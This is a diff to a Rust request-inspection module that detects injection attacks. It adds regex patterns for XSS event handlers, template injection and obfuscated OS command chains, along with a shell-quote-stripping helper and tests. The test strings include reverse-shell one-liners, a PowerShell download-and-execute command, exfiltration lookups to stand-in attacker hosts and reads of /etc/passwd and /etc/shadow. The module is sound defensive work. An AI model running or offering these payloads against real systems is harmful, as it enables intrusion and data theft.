@@ -183,7 +183,7 @@ pub fn construct(value: &[u8]) -> Option<Construct> {
         calls_for: Vec<u64>,
     }
     static TABLE: LazyLock<Table> = LazyLock::new(|| {
-        let table: [(Construct, &[&str], &str); 34] = [
+        let table: [(Construct, &[&str], &str); 35] = [
             // -- addresses a server must not be made to fetch
             // the metadata services of the clouds, however the address is written around them
             (("ssrf_cloud_metadata", SSRF, 9.0), &["169.254.", "100.100.100.200", "metadata.google", "fd00:ec2", "a9fe:a9fe", "/meta-data", "/computemetadata", "kubernetes.default", "metadata.packet"], r"(?i)\b169\.254\.169\.254\b|\b169\.254\.170\.2\b|\b100\.100\.100\.200\b|\bmetadata\.google\.internal\b|\bfd00:ec2::254\b|::ffff:a9fe:a9fe|/latest/meta-data\b|/computeMetadata/v1\b|\bkubernetes\.default\.svc\b|\bmetadata\.packet\.net\b"),
@@ -221,17 +221,21 @@ pub fn construct(value: &[u8]) -> Option<Construct> {
             (("gadget_class", OBJECT, 9.0), &["rowset", "templatesimpl", "org.apache.commons", "java.lang.", "javax.script", "urlclassloader", "objectdataprovider", "system.diagnostics", "system.configuration", "org.springframework", "org.codehaus", "bsh.interpreter"], r"com\.sun\.rowset\.JdbcRowSetImpl|(?:com\.sun\.)?org\.apache\.xalan\.(?:internal\.)?xsltc\.trax\.TemplatesImpl|org\.apache\.commons\.(?:collections\d?\.functors|beanutils\.BeanComparator)|java\.lang\.(?:Runtime|ProcessBuilder)\b|javax\.script\.ScriptEngineManager|java\.net\.URLClassLoader|System\.Windows\.Data\.ObjectDataProvider|System\.Diagnostics\.Process\b|System\.Configuration\.Install\.AssemblyInstaller|org\.springframework\.context\.support\.(?:ClassPathXml|FileSystemXml)ApplicationContext|org\.codehaus\.groovy\.runtime\.|bsh\.Interpreter"),
             // -- expressions for a template engine
             // the way into Python's and Node's internals from inside a template
-            (("template_internals", RCE, 9.0), &["__class__", "__mro__", "__subclasses__", "__globals__", "__builtins__", "__import__", "__base__", "__bases__", "mainmodule", "child_process", "_self.env", "freemarker", "getruntime", "@java", "t(java", "t(org", "t( ", "constructor.constructor"], r#"__(?:class|mro|subclasses|globals|builtins|import|bases?)__\s*[.\[(]|process\.mainModule\b|require\(\s*['"]child_process['"]\s*\)|_self\.env\.|freemarker\.template\.utility\.|getRuntime\(\)\s*\.\s*exec\s*\(|@java\.lang\.\w+@|\bT\(\s*(?:java|javax|org)\.[\w.]+\s*\)|constructor\.constructor\s*\("#),
-            (("template_code", RCE, 8.0), &["{php}", "<%", "%{", "${", "#{", "<#assign", "#set"], r"(?i)\{php\}|<%=?\s*(?:system|exec|eval|spawn|`|%x|io\.popen|kernel\.|file\.(?:read|open)|open3|__send__|require\s)|#\{\s*(?:`|%x\(|(?:system|exec|spawn)\s*\(|kernel\.|io\.popen|file\.read|__send__)|(?:[#$]\{|<%=?)\s*(?:global\.|root\.)?process\.(?:env|binding|kill|exit|execPath|execArgv|ppid|pid|getuid|dlopen|chdir|umask|argv)\b|(?:%|\$)\{\s*\(?\s*#[\w.]+\s*=|<#assign\s+\w+\s*=|#set\s*\(\s*\$\w+\s*=\s*\$"),
+            (("template_internals", RCE, 9.0), &["__class__", "__mro__", "__subclasses__", "__globals__", "__builtins__", "__import__", "__base__", "__bases__", "mainmodule", "child_process", "_self.env", "freemarker", "getruntime", "@java", "t(java", "t(org", "t( ", "constructor.constructor"], r#"__(?:class|mro|subclasses|globals|builtins|import|bases?)__\s*[.\[()]|process\.mainModule\b|require\(\s*['"]child_process['"]\s*\)|_self\.env\.|freemarker\.template\.utility\.|getRuntime\(\)\s*\.\s*exec\s*\(|@java\.lang\.\w+@|\bT\(\s*(?:java|javax|org)\.[\w.]+\s*\)|constructor\.constructor\s*\("#),
+            (("template_code", RCE, 8.0), &["{php}", "<%", "%{", "${", "#{", "<#assign", "#set", "$class"], r"(?i)\{php\}|<%=?\s*(?:system|exec|eval|spawn|`|%x|io\.popen|kernel\.|file\.(?:read|open)|open3|__send__|require\s)|#\{\s*(?:`|%x\(|(?:system|exec|spawn)\s*\(|kernel\.|io\.popen|file\.read|__send__)|(?:[#$]\{|<%=?)\s*(?:global\.|root\.)?process\.(?:env|binding|kill|exit|execPath|execArgv|ppid|pid|getuid|dlopen|chdir|umask|argv)\b|(?:%|\$)\{\s*\(?\s*#[\w.]+\s*=|<#assign\s+\w+\s*=|#set\s*\(\s*\$\w+\s*=|\$class\.inspect\s*\(|<%=?\s*(?:global\.)?process(?:\.\w+)?\s*%>"),
             // the multiplication every scanner tries first
             (("template_probe", RCE, 6.0), &["{{", "${", "#{", "*{", "<%="], r"(?:\{\{|\$\{|#\{|\*\{|<%=)\s*\d{1,5}\s*\*\s*'?\d{1,5}'?\s*(?:\}\}|\}|%>)"),
             // -- code written where text is expected
             (("php_code", RCE, 9.0), &["<?", "eval", "assert"], r"(?is)<\?(?:php\b|=).{0,200}?(?:\b(?:system|exec|eval|passthru|shell_exec|assert|popen|base64_decode|phpinfo)\s*\(|\$_(?:GET|POST|REQUEST|COOKIE|SERVER)\b|`)|\b(?:eval|assert)\s*\(\s*(?:base64_decode|gzinflate|str_rot13)\s*\("),
             (("server_side_include", RCE, 8.0), &["<!--", "<esi:"], r"(?i)<!--\s*#\s*(?:exec|include|echo|printenv)\b|<esi:(?:include|inline|eval|vars)\b"),
             (("class_loader", RCE, 9.0), &["classloader"], r"(?i)\bclass\s*(?:\.|\[\s*['\x22]?)\s*module\s*(?:\.|['\x22]?\s*\]\s*\[\s*['\x22]?)\s*classLoader\b"),
+            // an attribute closed and an event handler written after it, at the
+            // start of the value: `" onerror=`. Markup a page reports about
+            // itself has handlers inside its tags.
+            (("event_handler", "Cross Site Scripting", 7.0), &["onerror", "onload", "onclick", "ondblclick", "onauxclick", "oncontextmenu", "onmouse", "onpointer", "ontouch", "onkey", "onfocus", "onblur", "onwheel", "ontoggle", "onanimation", "ontransition", "onbegin", "onend", "onstart", "onshow", "onchange", "oninput", "onsubmit", "ondrag", "ondrop", "onscroll", "onresize", "onselect", "onpage", "onhashchange", "onpopstate", "onmessage", "oncopy", "onpaste", "oncut", "onplay", "onunload", "onbeforeunload", "onreadystatechange", "onsearch", "oninvalid", "onprogress"], r#"(?i)^[^<>]{0,30}?["'/]\s*on(?:error|load|click|dblclick|auxclick|contextmenu|mouse\w+|pointer\w+|touch\w+|key\w+|focus\w*|blur|wheel|toggle|animation\w+|transition\w+|begin|end|start|show|change|input|submit|drag\w*|drop|scroll|resize|select|page\w+|hashchange|popstate|message|copy|paste|cut|play|unload|beforeunload|readystatechange|search|invalid|loadstart|progress)\s*="#),
             // a command chained after what the field was meant to hold, at its start:
             // `x; id`, `| whoami`, `127.0.0.1 && cat /etc/passwd`
-            (("os_command_chain", RCE, 8.0), &["whoami", "id", "uname", "/etc/", "wget", "curl", "nc", "bash", "sh", "powershell", "certutil", "wmic", "ps", "ping", "nslookup", "sleep", "timeout", "cmd", "net", "systeminfo", "ifconfig", "ipconfig", "ls", "dir"], r#"(?i)^\s*[\w.'"@:/-]{0,40}\s*(?:;|\|\|?|&&?|\n|`|\$\()\s*(?:(?:whoami|id|uname|systeminfo|ifconfig|ipconfig|net\s+user)(?:\s+-a)?\s*(?:$|[;|&`)#>])|(?:cat\s+/etc/\w+|(?:wget|curl)\s+\S+|ncat?\s+\S+|(?:ba)?sh\s+-[ic]|powershell|certutil|wmic|ps\s+-?(?:ef|aux)|ping\s+-[cn]\s*\d+|nslookup\s+\S+|sleep\s+\d+|timeout\s+\d+|cmd(?:\.exe)?\s+/[ck]|ls\s+-la?|dir\s+[a-z]:)(?:\s|$|[;|&`)]))"#),
+            (("os_command_chain", RCE, 8.0), &["whoami", "id", "uname", "/etc/", "wget", "curl", "nc", "bash", "sh", "powershell", "certutil", "wmic", "ps", "ping", "nslookup", "sleep", "timeout", "cmd", "net", "systeminfo", "ifconfig", "ipconfig", "ls", "dir", "pwd", "mount", "hostname", "tasklist", "env", "schtasks", "dig"], r#"(?i)^\s*[\w.'"@:/-]{0,40}\s*(?:;|\|\|?|&&?|\n|`|\$\()\s*(?:(?:whoami|id|uname|systeminfo|ifconfig|ipconfig|net\s+user|pwd|mount|hostname|tasklist|printenv|env)(?:\s+-a)?\s*(?:$|[;|&`)#>])|(?:cat\s+/etc/\w+|(?:wget|curl)\s+\S+|ncat?\s+\S+|(?:ba)?sh\s+-[ic]|powershell|certutil|wmic|ps\s+-?(?:ef|aux)|ping\s+-[cn]\s*\d+|(?:nslookup|dig)\s+\S+|sleep\s+\d+|timeout\s+(?:/t\s+)?\d+|schtasks\s+/\w+|cmd(?:\.exe)?\s+/[ck]|ls\s+-la?|dir\s+[a-z]:)(?:\s|$|[;|&`)]))"#),
             // a shell handed to the network, or a payload fetched and run
             (("reverse_shell", RCE, 9.0), &["/dev/tcp", "/dev/udp", "nc ", "ncat", "nc.exe", "bash -i", "socat", "powershell", "certutil", "mshta", "regsvr32", "bitsadmin"], r"(?i)/dev/(?:tcp|udp)/[\w.-]+/\d+|\bnc(?:at)?(?:\.exe)?\s+(?:[\w.-]+\s+\d+\s+)?-\w*e\s+\S*(?:sh|bash|cmd(?:\.exe)?)\b|\bbash\s+-i\s+>&|\bsocat\b.{0,60}\bexec:|\bpowershell(?:\.exe)?\b.{0,80}(?:\biex\b|invoke-expression|downloadstring|\s-enc(?:odedcommand)?\s)|\bcertutil(?:\.exe)?\s+-urlcache\b|\bmshta(?:\.exe)?\s+(?:https?:|javascript:|vbscript:)|\bregsvr32\b.{0,40}/i:https?:|\bbitsadmin\b.{0,20}/transfer\b"),
             // a MongoDB query where a value was expected, written out as JSON
@@ -283,6 +287,41 @@ pub fn construct(value: &[u8]) -> Option<Construct> {
         return None;
     }
     TABLE.constructs.iter().enumerate().find(|(index, (_, re))| wanted & 1 << index != 0 && re.has_match(value)).map(|(_, (construct, _))| *construct)
+}
+
+/// What `construct` finds, and what it finds in a command once the shell's
+/// quoting is taken away: `w"h"o'am'i`, `who\ami` and `cat${IFS}/etc/passwd`
+/// all run the command they spell.
+pub fn construct_or_command(value: &[u8]) -> Option<Construct> {
+    construct(value).or_else(|| {
+        let plain = shell_words(value)?;
+        construct(&plain).filter(|(name, _, _)| matches!(*name, "os_command_chain" | "reverse_shell"))
+    })
+}
+
+fn shell_words(value: &[u8]) -> Option<Vec<u8>> {
+    if !value.iter().any(|c| matches!(c, b'\'' | b'"' | b'\\' | b'$')) {
+        return None;
+    }
+    let mut plain = Vec::with_capacity(value.len());
+    let mut at = 0;
+    while at < value.len() {
+        let rest = &value[at..];
+        if let Some(skip) = [&b"${IFS}"[..], b"$IFS"].iter().find(|s| rest.starts_with(s)).map(|s| s.len()) {
+            plain.push(b' ');
+            at += skip;
+            continue;
+        }
+        if rest.starts_with(b"$@") || rest.starts_with(b"$'") {
+            at += 1 + usize::from(rest[1] == b'@');
+            continue;
+        }
+        if !matches!(value[at], b'\'' | b'"' | b'\\') {
+            plain.push(value[at]);
+        }
+        at += 1;
+    }
+    (plain != value).then_some(plain)
 }
 
 /// Reported by the deep parser in place of a PHP object it is about to take
@@ -780,6 +819,17 @@ mod tests {
     }
 
     #[test]
+    fn commands_are_found_through_the_shells_quoting() {
+        let name = |value: &str| construct_or_command(value.as_bytes()).map(|(name, _, _)| name);
+        for value in ["| w\"h\"o\"a\"m\"i", "& whoa\\mi", "; $'whoami'", "x;cat${IFS}/etc/passwd", "|c'a't$IFS/etc/shadow"] {
+            assert_eq!(name(value), Some("os_command_chain"), "{value}");
+        }
+        for ordinary in ["it's \"whoami\" in the docs", "price: $5; it's id"] {
+            assert_eq!(name(ordinary), None, "{ordinary}");
+        }
+    }
+
+    #[test]
     fn constructs_are_found_and_ordinary_text_is_not() {
         let name = |value: &str| construct(value.as_bytes()).map(|(name, _, _)| name);
         for (value, expected) in [
@@ -867,6 +917,16 @@ mod tests {
             ("`sleep 10`", "os_command_chain"),
             ("$(curl http://evil.example/s)", "os_command_chain"),
             ("| ps -ef", "os_command_chain"),
+            ("&& mount", "os_command_chain"),
+            ("|| timeout /t 10", "os_command_chain"),
+            ("& dig $(hostname).attacker.com", "os_command_chain"),
+            ("|| schtasks /query", "os_command_chain"),
+            ("\" onerror=alert(1)", "event_handler"),
+            ("'/onload=x", "event_handler"),
+            ("#set($x=7*7)$x", "template_code"),
+            ("$class.inspect(\"java.lang.System\")", "template_code"),
+            ("<%= process.platform %>", "template_code"),
+            ("{%print(lipsum.__globals__)%}", "template_internals"),
             ("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "reverse_shell"),
             ("x | nc -e /bin/sh 10.0.0.1 4444", "reverse_shell"),
             ("powershell -nop -c \"iex(new-object net.webclient).downloadstring('http://a')\"", "reverse_shell"),
@@ -940,6 +1000,11 @@ mod tests {
             "Process.env holds the environment",
             "(&) means and",
             "f(x)(!y)",
+            "the onload= attribute runs a script",
+            "<button type=\"button\" class=\"button\" onclick=\"setLocation('/cart/')\">",
+            "she's online=yes",
+            "my env is dev; pwd is /home",
+            "we went to mount everest",
         ] {
             assert_eq!(name(ordinary), None, "{ordinary}");
         }
